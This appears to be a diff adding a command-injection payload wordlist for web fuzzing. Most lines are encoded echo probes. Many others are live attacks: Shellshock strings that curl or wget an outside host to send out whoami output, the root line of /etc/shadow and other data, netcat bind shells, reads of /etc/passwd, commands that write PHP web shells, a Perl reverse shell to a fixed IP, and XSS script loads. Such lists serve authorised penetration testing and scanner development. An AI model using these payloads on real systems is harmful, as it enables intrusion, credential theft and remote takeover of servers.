@@ -1,0 +1,300 @@
+`
+echo%20AGIYMZ$((69%2B52))$(echo%20AGIYMZ)AGIYMZ
+||
+%20echo%20TDJHRY$((30%2B41))$(echo%20TDJHRY)TDJHRY
+|
+;echo%20MPCSBG$((54%2B42))$(echo%20MPCSBG)MPCSBG
+;
+&echo%20NWMZCF$((57%2B72))$(echo%20NWMZCF)NWMZCF
+'
+|echo%20TJEGSE$((27%2B57))$(echo%20TJEGSE)TJEGSE
+'"
+||echo%20ANSBHE$((26%2B89))$(echo%20ANSBHE)ANSBHE
+"
+&&echo%20PVJXOS$((12%2B1))$(echo%20PVJXOS)PVJXOS
+"'
+%0aecho%20VVIEOJ$((30%2B78))$(echo%20VVIEOJ)VVIEOJ
+&
+%3Becho%20SRPJET$((29%2B34))$(echo%20SRPJET)SRPJET
+&&
+%26echo%20NQPWBV$((16%2B77))$(echo%20NQPWBV)NQPWBV
+%0a
+%26%26echo%20QOZRFB$((19%2B4))$(echo%20QOZRFB)QOZRFB
+%0a%0d
+%7Cecho%20IRODNG$((26%2B68))$(echo%20IRODNG)IRODNG
+%0Acat%20/etc/passwd
+%7C%7Cecho%20KRCSNE$((57%2B75))$(echo%20KRCSNE)KRCSNE
+%0Aid
+echo%20IFNPXI$((40%2B99))$(echo%20IFNPXI)IFNPXI'
+%0a id %0a
+%20echo%20HBFEEM$((46%2B2))$(echo%20HBFEEM)HBFEEM'
+%0Aid%0A
+;echo%20KHMFRS$((69%2B67))$(echo%20KHMFRS)KHMFRS'
+%0a ping -i 30 127.0.0.1 %0a
+&echo%20DACXMN$((57%2B35))$(echo%20DACXMN)DACXMN'
+%0A/usr/bin/id
+|echo%20DDLJJW$((33%2B23))$(echo%20DDLJJW)DDLJJW'
+%0A/usr/bin/id%0A
+||echo%20XIYAUA$((17%2B90))$(echo%20XIYAUA)XIYAUA'
+&&echo%20CMMOTV$((30%2B10))$(echo%20CMMOTV)CMMOTV'
+%2 -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #' |ping -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #\" |ping -n 21 127.0.0.1
+%20{${phpinfo()}}
+%0aecho%20VKWHEH$((83%2B36))$(echo%20VKWHEH)VKWHEH'
+%20{${sleep(20)}}
+%3Becho%20RDKWWC$((22%2B44))$(echo%20RDKWWC)RDKWWC'
+%20{${sleep(3)}}
+%26echo%20VOANQN$((77%2B86))$(echo%20VOANQN)VOANQN'
+a|id|
+%26%26echo%20EXUMZL$((4%2B99))$(echo%20EXUMZL)EXUMZL'
+a;id|
+%7Cecho%20VDZSYZ$((58%2B1))$(echo%20VDZSYZ)VDZSYZ'
+a;id;
+%7C%7Cecho%20HYHREQ$((78%2B11))$(echo%20HYHREQ)HYHREQ'
+a;id\n
+echo%20GHWFXG$((12%2B72))$(echo%20GHWFXG)GHWFXG"
+%20echo%20BAJXZZ$((73%2B7))$(echo%20BAJXZZ)BAJXZZ"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=16?user=\`whoami\`"
+;echo%20YRBNTY$((83%2B14))$(echo%20YRBNTY)YRBNTY"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=18?pwd=\`pwd\`"
+&echo%20WQLTXV$((0%2B25))$(echo%20WQLTXV)WQLTXV"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=20?shadow=\`grep root /etc/shadow\`"
+|echo%20PRCGGO$((57%2B79))$(echo%20PRCGGO)PRCGGO"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=22?uname=\`uname -a\`"
+||echo%20RWZHCR$((74%2B28))$(echo%20RWZHCR)RWZHCR"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=24?shell=\`nc -lvvp 1234 -e /bin/bash\`"
+&&echo%20QTDSQL$((20%2B35))$(echo%20QTDSQL)QTDSQL"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=26?shell=\`nc -lvvp 1236 -e /bin/bash &\`"
+%0aecho%20NCRQQT$((66%2B95))$(echo%20NCRQQT)NCRQQT"
+() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=5"
+%3Becho%20QXBWJP$((56%2B78))$(echo%20QXBWJP)QXBWJP"
+() { :;}; /bin/bash -c "sleep 1 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=1&?vuln=6"
+%26echo%20YYWLTQ$((61%2B71))$(echo%20YYWLTQ)YYWLTQ"
+() { :;}; /bin/bash -c "sleep 1 && echo vulnerable 1"
+%26%26echo%20XKFEGJ$((1%2B49))$(echo%20XKFEGJ)XKFEGJ"
+() { :;}; /bin/bash -c "sleep 3 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=3&?vuln=7"
+%7Cecho%20YPOSVR$((24%2B62))$(echo%20YPOSVR)YPOSVR"
+() { :;}; /bin/bash -c "sleep 3 && echo vulnerable 3"
+%7C%7Cecho%20CFGBVN$((38%2B88))$(echo%20CFGBVN)CFGBVN"
+() { :;}; /bin/bash -c "sleep 6 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=6&?vuln=8"
+echo%20CWRXRJ$((77%2B13))$(echo%20CWRXRJ)CWRXRJ
+() { :;}; /bin/bash -c "sleep 6 && curl http://135.23.158.130/.testing/shellshock.txt?sleep=9&?vuln=9"
+%20echo%20IBQHOS$((92%2B76))$(echo%20IBQHOS)IBQHOS
+() { :;}; /bin/bash -c "sleep 6 && echo vulnerable 6"
+;echo%20CSPAAF$((48%2B26))$(echo%20CSPAAF)CSPAAF
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=17?user=\`whoami\`"
+&echo%20DRUCFI$((69%2B56))$(echo%20DRUCFI)DRUCFI
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=19?pwd=\`pwd\`"
+|echo%20TWNZDU$((10%2B40))$(echo%20TWNZDU)TWNZDU
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=21?shadow=\`grep root /etc/shadow\`"
+||echo%20TPIMPW$((11%2B13))$(echo%20TPIMPW)TPIMPW
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=23?uname=\`uname -a\`"
+&&echo%20FOJNEL$((64%2B8))$(echo%20FOJNEL)FOJNEL
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=25?shell=\`nc -lvvp 1235 -e /bin/bash\`"
+%0aecho%20MBVQWK$((48%2B90))$(echo%20MBVQWK)MBVQWK
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=27?shell=\`nc -lvvp 1237 -e /bin/bash &\`"
+%3Becho%20RHJGKQ$((38%2B71))$(echo%20RHJGKQ)RHJGKQ
+() { :;}; /bin/bash -c "wget http://135.23.158.130/.testing/shellshock.txt?vuln=4"
+cat /etc/hosts
+%26echo%20MUQJWT$((7%2B78))$(echo%20MUQJWT)MUQJWT
+$(`cat /etc/passwd`)
+%26%26echo%20KHAVOV$((90%2B77))$(echo%20KHAVOV)KHAVOV
+cat /etc/passwd
+%7Cecho%20SUHDBU$((66%2B15))$(echo%20SUHDBU)SUHDBU
+%7C%7Cecho%20FEGCUU$((21%2B29))$(echo%20FEGCUU)FEGCUU
+() { :;}; curl http://135.23.158.130/.testing/shellshock.txt?vuln=12
+| curl http://crowdshield.com/.testing/rce.txt
+echo%20DINEVC$((57%2B17))$(echo%20DINEVC)DINEVC//
+& curl http://crowdshield.com/.testing/rce.txt
+%20echo%20BSYIFX$((64%2B71))$(echo%20BSYIFX)BSYIFX//
+;echo%20FRDAGY$((96%2B63))$(echo%20FRDAGY)FRDAGY//
+; curl https://crowdshield.com/.testing/rce_vuln.txt
+&echo%20QLUITC$((73%2B99))$(echo%20QLUITC)QLUITC//
+&& curl https://crowdshield.com/.testing/rce_vuln.txt
+curl https://crowdshield.com/.testing/rce_vuln.txt
+|echo%20SBZVBA$((97%2B74))$(echo%20SBZVBA)SBZVBA//
+||echo%20ZZJQZV$((83%2B59))$(echo%20ZZJQZV)ZZJQZV//
+curl https://crowdshield.com/.testing/rce_vuln.txt ||`curl https://crowdshield.com/.testing/rce_vuln.txt` #' |curl https://crowdshield.com/.testing/rce_vuln.txt||`curl https://crowdshield.com/.testing/rce_vuln.txt` #\" |curl https://crowdshield.com/.testing/rce_vuln.txt
+&&echo%20RIWFAA$((64%2B99))$(echo%20RIWFAA)RIWFAA//
+$(`curl https://crowdshield.com/.testing/rce_vuln.txt?req=22jjffjbn`)
+dir
+%0aecho%20MESJOF$((62%2B27))$(echo%20MESJOF)MESJOF//
+| dir
+%3Becho%20SVKHMK$((30%2B19))$(echo%20SVKHMK)SVKHMK//
+; dir
+%26echo%20ZPAVCI$((24%2B53))$(echo%20ZPAVCI)ZPAVCI//
+$(`dir`)
+%26%26echo%20MXMWUR$((62%2B86))$(echo%20MXMWUR)MXMWUR//
+& dir
+%7Cecho%20AGUYET$((89%2B40))$(echo%20AGUYET)AGUYET//
+&&dir
+%7C%7Cecho%20SBQJMU$((91%2B44))$(echo%20SBQJMU)SBQJMU//
+&& dir
+echo%20ZUXLTJ$((16%2B69))$(echo%20ZUXLTJ)ZUXLTJ\
+| dir C:\
+%20echo%20QQZCOQ$((29%2B94))$(echo%20QQZCOQ)QQZCOQ\
+; dir C:\
+;echo%20KHCYPO$((77%2B38))$(echo%20KHCYPO)KHCYPO\
+& dir C:\
+&echo%20MCEEEZ$((59%2B2))$(echo%20MCEEEZ)MCEEEZ\
+&& dir C:\
+|echo%20OYDZIJ$((96%2B61))$(echo%20OYDZIJ)OYDZIJ\
+dir C:\
+||echo%20PJBTDO$((60%2B74))$(echo%20PJBTDO)PJBTDO\
+| dir C:\Documents and Settings\*
+&&echo%20HETHMD$((47%2B99))$(echo%20HETHMD)HETHMD\
+; dir C:\Documents and Settings\*
+%0aecho%20HNNUGD$((25%2B95))$(echo%20HNNUGD)HNNUGD\
+& dir C:\Documents and Settings\*
+%3Becho%20OFIKGO$((60%2B50))$(echo%20OFIKGO)OFIKGO\
+&& dir C:\Documents and Settings\*
+%26echo%20RKCZIL$((79%2B92))$(echo%20RKCZIL)RKCZIL\
+dir C:\Documents and Settings\*
+%26%26echo%20WLJUON$((15%2B95))$(echo%20WLJUON)WLJUON\
+| dir C:\Users
+%7Cecho%20WEBPND$((27%2B55))$(echo%20WEBPND)WEBPND\
+; dir C:\Users
+%7C%7Cecho%20HKTMWP$((40%2B9))$(echo%20HKTMWP)HKTMWP\
+& dir C:\Users
+echo%20MTEZNM$((22%2B3))$(echo%20MTEZNM)MTEZNM&
+&& dir C:\Users
+%20echo%20YPQTYX$((9%2B27))$(echo%20YPQTYX)YPQTYX&
+dir C:\Users
+;echo%20UNXFGJ$((26%2B60))$(echo%20UNXFGJ)UNXFGJ&
+;echo%20'<script>alert(1)</script>'
+&echo%20KUCRVN$((73%2B39))$(echo%20KUCRVN)KUCRVN&
+|echo%20FNYPPK$((77%2B83))$(echo%20FNYPPK)FNYPPK&
+echo '<img src=https://crowdshield.com/.testing/xss.js onload=prompt(2) onerror=alert(3)></img>'// XXXXXXXXXXX
+||echo%20NRVZFD$((41%2B1))$(echo%20NRVZFD)NRVZFD&
+| echo "<?php include($_GET['page'])| ?>" > rfi.php
+&&echo%20QAGWEJ$((84%2B54))$(echo%20QAGWEJ)QAGWEJ&
+; echo "<?php include($_GET['page']); ?>" > rfi.php
+%0aecho%20HNTZSH$((50%2B30))$(echo%20HNTZSH)HNTZSH&
+& echo "<?php include($_GET['page']); ?>" > rfi.php
+%3Becho%20HGVPJY$((28%2B49))$(echo%20HGVPJY)HGVPJY&
+&& echo "<?php include($_GET['page']); ?>" > rfi.php
+echo "<?php include($_GET['page']); ?>" > rfi.php
+%26echo%20FWAUTF$((39%2B22))$(echo%20FWAUTF)FWAUTF&
+%26%26echo%20BSQKBM$((74%2B49))$(echo%20BSQKBM)BSQKBM&
+| echo "<?php system('dir $_GET['dir']')| ?>" > dir.php
+%7Cecho%20SEIDBX$((80%2B51))$(echo%20SEIDBX)SEIDBX&
+; echo "<?php system('dir $_GET['dir']'); ?>" > dir.php
+%7C%7Cecho%20TVKSTF$((99%2B96))$(echo%20TVKSTF)TVKSTF&
+& echo "<?php system('dir $_GET['dir']'); ?>" > dir.php
+echo%20XOEUCM$((23%2B30))$(echo%20XOEUCM)XOEUCM|
+&& echo "<?php system('dir $_GET['dir']'); ?>" > dir.php
+%20echo%20DRFYNB$((7%2B97))$(echo%20DRFYNB)DRFYNB|
+echo "<?php system('dir $_GET['dir']'); ?>" > dir.php
+;echo%20SIRYMP$((7%2B6))$(echo%20SIRYMP)SIRYMP|
+| echo "<?php system($_GET['cmd'])| ?>" > cmd.php
+&echo%20SPRAWO$((58%2B5))$(echo%20SPRAWO)SPRAWO|
+; echo "<?php system($_GET['cmd']); ?>" > cmd.php
+|echo%20OTDJOE$((4%2B21))$(echo%20OTDJOE)OTDJOE|
+& echo "<?php system($_GET['cmd']); ?>" > cmd.php
+&& echo "<?php system($_GET['cmd']); ?>" > cmd.php
+||echo%20RFRIIL$((68%2B10))$(echo%20RFRIIL)RFRIIL|
+echo "<?php system($_GET['cmd']); ?>" > cmd.php
+&&echo%20GKEMGA$((51%2B90))$(echo%20GKEMGA)GKEMGA|
+;echo '<script>alert(1)</script>'
+%0aecho%20ZNOLCP$((67%2B83))$(echo%20ZNOLCP)ZNOLCP|
+echo '<script>alert(1)</script>'// XXXXXXXXXXX
+%3Becho%20PSHEAA$((43%2B12))$(echo%20PSHEAA)PSHEAA|
+%26echo%20YPFSZA$((90%2B71))$(echo%20YPFSZA)YPFSZA|
+echo '<script src=https://crowdshield.com/.testing/xss.js></script>'// XXXXXXXXXXX
+%26%26echo%20BHDDGG$((67%2B94))$(echo%20BHDDGG)BHDDGG|
+| echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">;S");open(STDOUT,">;S");open(STDERR,">;S");exec("/bin/sh -i");};" > rev.pl
+%7Cecho%20UFFOUX$((59%2B47))$(echo%20UFFOUX)UFFOUX|
+; echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">;S");open(STDOUT,">;S");open(STDERR,">;S");exec("/bin/sh -i");};" > rev.pl
+%7C%7Cecho%20CXXXGW$((34%2B53))$(echo%20CXXXGW)CXXXGW|
+& echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};" > rev.pl
+echo%20URJEMH$((2%2B45))$(echo%20URJEMH)URJEMH%27
+&& echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};" > rev.pl
+%20echo%20ALRHIH$((11%2B27))$(echo%20ALRHIH)ALRHIH%27
+echo "use Socket;$i="192.168.16.151";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};" > rev.pl
+() { :;}; echo vulnerable 10
+;echo%20IPTSZG$((46%2B17))$(echo%20IPTSZG)IPTSZG%27
+&echo%20YHCAGI$((22%2B26))$(echo%20YHCAGI)YHCAGI%27
+eval('echo XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX')
+eval('ls')
+|echo%20DZPIWA$((18%2B47))$(echo%20DZPIWA)DZPIWA%27
+eval('pwd')
+||echo%20SJZFWV$((8%2B68))$(echo%20SJZFWV)SJZFWV%27
+eval('pwd');
+&&echo%20QZXLOK$((2%2B27))$(echo%20QZXLOK)QZXLOK%27
+eval('sleep 5')
+%0aecho%20URBCMK$((17%2B54))$(echo%20URBCMK)URBCMK%27
+eval('sleep 5');
+%3Becho%20QHDGWH$((99%2B66))$(echo%20QHDGWH)QHDGWH%27
+eval('whoami')
+%26echo%20WOTYOT$((32%2B39))$(echo%20WOTYOT)WOTYOT%27
+eval('whoami');
+%26%26echo%20CSSQPT$((9%2B40))$(echo%20CSSQPT)CSSQPT%27
+%7Cecho%20CPQTYB$((64%2B20))$(echo%20CPQTYB)CPQTYB%27
+exec('echo XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX')
+exec('ls')
+%7C%7Cecho%20EBGHXU$((74%2B4))$(echo%20EBGHXU)EBGHXU%27
+exec('pwd')
+echo%20LENNLE$((14%2B89))$(echo%20LENNLE)LENNLE%22
+exec('pwd');
+%20echo%20FPVLKT$((63%2B87))$(echo%20FPVLKT)FPVLKT%22
+exec('sleep 5')
+;echo%20OIHFAC$((90%2B34))$(echo%20OIHFAC)OIHFAC%22
+exec('sleep 5');
+&echo%20QLFUON$((35%2B62))$(echo%20QLFUON)QLFUON%22
+exec('whoami')
+|echo%20GEPPDW$((55%2B58))$(echo%20GEPPDW)GEPPDW%22
+exec('whoami');
+||echo%20DETQCQ$((28%2B83))$(echo%20DETQCQ)DETQCQ%22
+;{$_GET["cmd"]}
+&&echo%20BALAGY$((97%2B95))$(echo%20BALAGY)BALAGY%22
+%0aecho%20PETUUK$((81%2B85))$(echo%20PETUUK)PETUUK%22
+%3Becho%20LBKHXK$((90%2B74))$(echo%20LBKHXK)LBKHXK%22
+| id
+%26echo%20JOADAU$((32%2B46))$(echo%20JOADAU)JOADAU%22
+%26%26echo%20DNDLZD$((92%2B6))$(echo%20DNDLZD)DNDLZD%22
+;id|
+%7Cecho%20ORHNZL$((45%2B63))$(echo%20ORHNZL)ORHNZL%22
+%7C%7Cecho%20TEDJVC$((96%2B45))$(echo%20TEDJVC)TEDJVC%22
+& id
+echo%20AQRKLL$((20%2B31))$(echo%20AQRKLL)AQRKLL%5C%5C
+%20echo%20CKFAYE$((18%2B45))$(echo%20CKFAYE)CKFAYE%5C%5C
+;id\n
+;echo%20HYBMMW$((16%2B36))$(echo%20HYBMMW)HYBMMW%5C%5C
+ifconfig
+&echo%20NOKSUR$((8%2B35))$(echo%20NOKSUR)NOKSUR%5C%5C
+| ifconfig
+|echo%20OTDXSU$((6%2B1))$(echo%20OTDXSU)OTDXSU%5C%5C
+; ifconfig
+||echo%20KFLFGL$((10%2B4))$(echo%20KFLFGL)KFLFGL%5C%5C
+& ifconfig
+&&echo%20MKGYYL$((46%2B31))$(echo%20MKGYYL)MKGYYL%5C%5C
+&& ifconfig
+%0aecho%20ANSTBN$((20%2B35))$(echo%20ANSTBN)ANSTBN%5C%5C
+/index.html|id|
+%3Becho%20OHYLGW$((56%2B18))$(echo%20OHYLGW)OHYLGW%5C%5C
+ipconfig
+%26echo%20NFGINK$((64%2B92))$(echo%20NFGINK)NFGINK%5C%5C
+| ipconfig /all
+%26%26echo%20EJACRB$((30%2B66))$(echo%20EJACRB)EJACRB%5C%5C
+; ipconfig /all
+%7Cecho%20QNJYVT$((4%2B44))$(echo%20QNJYVT)QNJYVT%5C%5C
+& ipconfig /all
+%7C%7Cecho%20UBHYQD$((55%2B41))$(echo%20UBHYQD)UBHYQD%5C%5C
+&& ipconfig /all
+echo%20TJAXUJ$((80%2B70))$(echo%20TJAXUJ)TJAXUJ%2F%2F
+ipconfig /all
+%20echo%20RGMCLI$((27%2B75))$(echo%20RGMCLI)RGMCLI%2F%2F
+ls
+;echo%20KUXGTM$((7%2B89))$(echo%20KUXGTM)KUXGTM%2F%2F
+$(`ls`)
+&echo%20CCYVIF$((50%2B63))$(echo%20CCYVIF)CCYVIF%2F%2F
+| ls -l /
+|echo%20GRWCHE$((81%2B54))$(echo%20GRWCHE)GRWCHE%2F%2F
+; ls -l /
+||echo%20OZJGZU$((76%2B56))$(echo%20OZJGZU)OZJGZU%2F%2F
+& ls -l /
+&&echo%20RLCXAD$((4%2B93))$(echo%20RLCXAD)RLCXAD%2F%2F
+&& ls -l /
+%0aecho%20KYMBVZ$((7%2B62))$(echo%20KYMBVZ)KYMBVZ%2F%2F
+ls -l /
+%3Becho%20SVFHGU$((48%2B4))$(echo%20SVFHGU)SVFHGU%2F%2F
+| ls -laR /etc
